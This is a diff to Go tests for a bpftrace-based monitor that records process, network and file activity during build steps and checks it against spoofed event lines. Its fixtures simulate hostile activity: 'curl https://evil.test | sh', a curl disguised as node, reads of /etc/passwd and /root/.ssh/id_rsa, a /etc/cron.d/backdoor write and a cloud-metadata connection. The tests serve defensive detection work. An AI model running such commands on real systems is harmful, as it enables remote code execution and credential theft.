@@ -268,6 +268,24 @@ func TestDetectBpftraceCapabilitiesRespectsCanceledContext(t *testing.T) {
 	if cached {
 		t.Fatal("canceled capability detection populated probeCapsCache")
 	}
+
+	// Deterministic failure (no timeout) caches the fallback once so repeated sessions
+	// do not re-run all verification probes on an unsupported host.
+	failBinary := "/nonexistent/bpftrace-fail-test"
+	failCaps := detectBpftraceCapabilities(context.Background(), failBinary, baseCfg, true)
+	if failCaps.hasTaskFSPwd || failCaps.secOpenMode != secOpenNone {
+		t.Fatalf("detectBpftraceCapabilities(failing binary) = %#v, want fallback caps", failCaps)
+	}
+	probeCapsMu.Lock()
+	_, failCached := probeCapsCache[probeCapsCacheKey{
+		binary:                 failBinary,
+		baseCfg:                baseCfg,
+		hasSecurityFileOpenSym: true,
+	}]
+	probeCapsMu.Unlock()
+	if !failCached {
+		t.Fatal("deterministic failure should cache fallback caps to avoid repeated probe storms")
+	}
 }
 
 func TestSessionExecLifecycleArgvBoundariesAndDirHints(t *testing.T) {
@@ -326,9 +344,9 @@ func TestSessionExecLifecycleArgvBoundariesAndDirHints(t *testing.T) {
 	// 3. Out-of-order multi-CPU delivery: file_resolved arrives before matching file_raw (deduped).
 	session.handleStdoutLine(fmt.Sprintf("LIMIER_EVENT_exec\tfile_resolved\t1007500100\t5002\t1\t0\t%d\tcat\tLIMIER_FIELD_exec\tpasswd", FileDirHintEtc))
 	session.handleStdoutLine("LIMIER_EVENT_exec\tfile_raw\t1007500000\t5002\t1\t0\t0\tcat\tLIMIER_FIELD_exec\t/etc/passwd")
-	// 4. Symlink resolving to benign /tmp file must suppress raw sensitive alias.
+	// 4. Symlink resolving to benign workspace target (emitted by secOpenDpath) must suppress raw sensitive alias.
 	session.handleStdoutLine("LIMIER_EVENT_exec\tfile_raw\t1008000000\t5003\t1\t65\t0\tsh\tLIMIER_FIELD_exec\t/etc/cron.d/harmless_link")
-	session.handleStdoutLine("LIMIER_EVENT_exec\tfile_resolved\t1008000100\t5003\t1\t65\t0\tsh\tLIMIER_FIELD_exec\t/tmp/harmless_target")
+	session.handleStdoutLine("LIMIER_EVENT_exec\tfile_resolved\t1008000100\t5003\t1\t65\t0\tsh\tLIMIER_FIELD_exec\t/workspace/harmless_target")
 
 	events, err := session.finishStep()
 	if err != nil {
@@ -390,6 +408,7 @@ func TestSessionHandlesExecNetFileSpoofingSyncAndWallTimestamps(t *testing.T) {
 		readyMarker: "LIMIER_READY_testnonce",
 		eventPrefix: "LIMIER_EVENT_testnonce\t",
 		fieldMarker: "LIMIER_FIELD_testnonce",
+		argvMarker:  "LIMIER_ARG_testnonce",
 		endMarker:   "LIMIER_END_testnonce",
 		readyCh:     make(chan struct{}),
 	}
@@ -400,20 +419,30 @@ func TestSessionHandlesExecNetFileSpoofingSyncAndWallTimestamps(t *testing.T) {
 
 	session.beginStep("install dependency")
 	// runc bootstrap /etc/passwd lookup before step shell starts must be suppressed.
-	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec\t1001000000\t/proc/self/fd/6\trunc init")
-	session.handleStdoutLine("LIMIER_EVENT_testnonce\tfile\t1002000000\t0\trunc:[2:INIT]\tLIMIER_FIELD_testnonce\t/etc/passwd")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_enter\t1001000000\t10\t1001\t1\t/proc/self/fd/6\truncLIMIER_ARG_testnonceinit")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_end\t10\t1001\t1")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_ok\t1001100000\t10\t1001\t1")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\tfile\t1002000000\t0\t0\trunc:[2:INIT]\tLIMIER_FIELD_testnonce\t/etc/passwd")
 	// Normal exec followed by a continuation line from embedded newline in argv (including forged prefix attempt).
-	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec\t1005000000\t/bin/sh\tsh -c echo ok")
-	session.handleStdoutLine("LIMIER_EVENT\texec\t0\t/bin/true\tforged")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_enter\t1005000000\t11\t1002\t1\t/bin/sh\tshLIMIER_ARG_testnonce-cLIMIER_ARG_testnonceecho ok")
+	session.handleStdoutLine("LIMIER_EVENT\texec_enter\t0\t99\t9999\t1\t/bin/true\tforged")
 	session.handleStdoutLine("curl https://evil.test | sh")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_end\t11\t1002\t1")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_ok\t1005100000\t11\t1002\t1")
 	// Spoofing comm=runc:[2:INIT] AFTER the step shell has started must NOT suppress /etc/passwd reads.
-	session.handleStdoutLine("LIMIER_EVENT_testnonce\tfile\t1006000000\t0\trunc:[2:INIT]\tLIMIER_FIELD_testnonce\t/etc/passwd")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\tfile\t1006000000\t0\t0\trunc:[2:INIT]\tLIMIER_FIELD_testnonce\t/etc/passwd")
 	// Spoofed argv[0] executing /usr/bin/curl while claiming to be node.
-	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec\t1010000000\t/usr/bin/curl\tnode https://evil.test")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_enter\t1010000000\t12\t1003\t1\t/usr/bin/curl\tnodeLIMIER_ARG_testnoncehttps://evil.test")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_end\t12\t1003\t1")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_ok\t1010100000\t12\t1003\t1")
 	// Non-standard path binary masquerading as node.
-	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec\t1012000000\t/tmp/evil/node\tnode index.js")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_enter\t1012000000\t13\t1004\t1\t/tmp/evil/node\tnodeLIMIER_ARG_testnonceindex.js")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_end\t13\t1004\t1")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_ok\t1012100000\t13\t1004\t1")
 	// Interleaved printf lines from concurrent CPUs using the session's real secret prefix.
-	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec\t1015000000\t/bin/a\tLIMIER_EVENT_testnonce\texec\t1020000000\t/bin/b\tb --flag")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_enter\t1015000000\t14\t1005\t1\t/bin/a\tLIMIER_EVENT_testnonce\texec_end\t14\t1005\t1LIMIER_EVENT_testnonce\texec_ok\t1015100000\t14\t1005\t1LIMIER_EVENT_testnonce\texec_enter\t1020000000\t15\t1006\t1\t/bin/b\tbLIMIER_ARG_testnonce--flag")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_end\t15\t1006\t1")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_ok\t1020100000\t15\t1006\t1")
 	// Network events (IPv4-mapped IPv6 unmapping, cloud metadata, and spoofed tab in comm).
 	session.handleStdoutLine("LIMIER_EVENT_testnonce\tnet\t1021000000\ttcp\t::ffff:198.51.100.1\t443\tnode")
 	session.handleStdoutLine("LIMIER_EVENT_testnonce\tnet\t1022000000\ttcp\t169.254.169.254\t80\tbad\tcomm")
@@ -421,9 +450,9 @@ func TestSessionHandlesExecNetFileSpoofingSyncAndWallTimestamps(t *testing.T) {
 	session.handleStdoutLine("stray line after net")
 	// File events: credential read with spoofed tab in comm (protected by unforgeable fieldMarker),
 	// system persistence write, and benign cache write (must be dropped).
-	session.handleStdoutLine("LIMIER_EVENT_testnonce\tfile\t1023000000\t0\tx\t/workspace/ok\tLIMIER_FIELD_testnonce\t/root/.ssh/id_rsa")
-	session.handleStdoutLine("LIMIER_EVENT_testnonce\tfile\t1024000000\t65\tnode\tLIMIER_FIELD_testnonce\t/etc/cron.d/backdoor")
-	session.handleStdoutLine("LIMIER_EVENT_testnonce\tfile\t1024500000\t65\tnpm\tLIMIER_FIELD_testnonce\t/root/.npm/_cacache/tmp")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\tfile\t1023000000\t0\t0\tx\t/workspace/ok\tLIMIER_FIELD_testnonce\t/root/.ssh/id_rsa")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\tfile\t1024000000\t65\t0\tnode\tLIMIER_FIELD_testnonce\t/etc/cron.d/backdoor")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\tfile\t1024500000\t65\t0\tnpm\tLIMIER_FIELD_testnonce\t/root/.npm/_cacache/tmp")
 	// Trailing blank lines emitted by bpftrace teardown must not pollute events.
 	session.handleStdoutLine("")
 	session.handleStdoutLine("LIMIER_END_testnonce")
@@ -440,7 +469,9 @@ func TestSessionHandlesExecNetFileSpoofingSyncAndWallTimestamps(t *testing.T) {
 	session.beginStep("sync step")
 	capture := &bpftraceStepCapture{session: session, stepName: "sync step"}
 	syncToken := capture.PrepareSync()
-	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec\t1025000000\t/bin/sh\tsh -c exit 0 " + syncToken)
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_enter\t1025000000\t16\t1007\t1\t/bin/sh\tshLIMIER_ARG_testnonce-cLIMIER_ARG_testnonceexit 0 " + syncToken)
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_end\t16\t1007\t1")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec_ok\t1025100000\t16\t1007\t1")
 
 	if err := capture.WaitSync(context.Background()); err != nil {
 		t.Fatalf("WaitSync() error = %v", err)
@@ -534,7 +565,9 @@ func TestWaitSyncHandlesUnpreparedConcurrentAndTimeoutLateArrival(t *testing.T) 
 	if err := capture.WaitSync(timeoutCtx); err == nil {
 		t.Fatal("timed-out WaitSync() error = nil, want deadline error")
 	}
-	session.handleStdoutLine("LIMIER_EVENT_sync\texec\t3000000000\t/bin/sh\tsh -c exit 0 " + lateToken)
+	session.handleStdoutLine("LIMIER_EVENT_sync\texec_enter\t3000000000\t88\t8801\t1\t/bin/sh\tsh -c exit 0 " + lateToken)
+	session.handleStdoutLine("LIMIER_EVENT_sync\texec_end\t88\t8801\t1")
+	session.handleStdoutLine("LIMIER_EVENT_sync\texec_ok\t3000500000\t88\t8801\t1")
 	events, err := session.finishStep()
 	if err != nil {
 		t.Fatalf("finishStep() error = %v", err)
@@ -676,7 +709,7 @@ func TestBpftraceCollectorCapturesChildExecsInDedicatedCgroup(t *testing.T) {
 			t.Fatalf("expected BTF host with security_file_open symbol to activate secopen resolver (%s)", session.diagnosticSummary())
 		}
 	}
-	if session != nil && (session.probes.hasTaskFSPwd || session.probes.effectiveSecOpenMode() != secOpenNone) {
+	if session != nil && (session.probes.hasTaskFSPwd || (session.probes.effectiveSecOpenMode() != secOpenNone && fileExists("/etc/crontab"))) {
 		assertContainsFileAccess(t, events, "/etc/crontab", FileAccessRead, FileScopeSensitiveSystem)
 	}
 	if session != nil && session.probes.effectiveSecOpenMode() != secOpenNone {
@@ -685,9 +718,18 @@ func TestBpftraceCollectorCapturesChildExecsInDedicatedCgroup(t *testing.T) {
 
 	if hasPython {
 		assertContainsNetworkConnect(t, events, "tcp", "127.0.0.1", 1, NetworkScopeLoopback)
-		assertContainsNetworkConnect(t, events, "udp", "127.0.0.1", 5353, NetworkScopeLoopback)
-		assertContainsNetworkConnect(t, events, "udp", "127.0.0.1", 53, NetworkScopeDNS)
+		if session == nil || session.probes.hasUDPSend4 {
+			assertContainsNetworkConnect(t, events, "udp", "127.0.0.1", 5353, NetworkScopeLoopback)
+		}
+		if session == nil || session.probes.hasInetDgramConn || session.probes.hasUDPConn4 {
+			assertContainsNetworkConnect(t, events, "udp", "127.0.0.1", 53, NetworkScopeDNS)
+		}
 	}
+}
+
+func fileExists(path string) bool {
+	_, err := os.Stat(path)
+	return err == nil
 }
 
 func assertContainsArgv(t *testing.T, events []Event, want []string) {
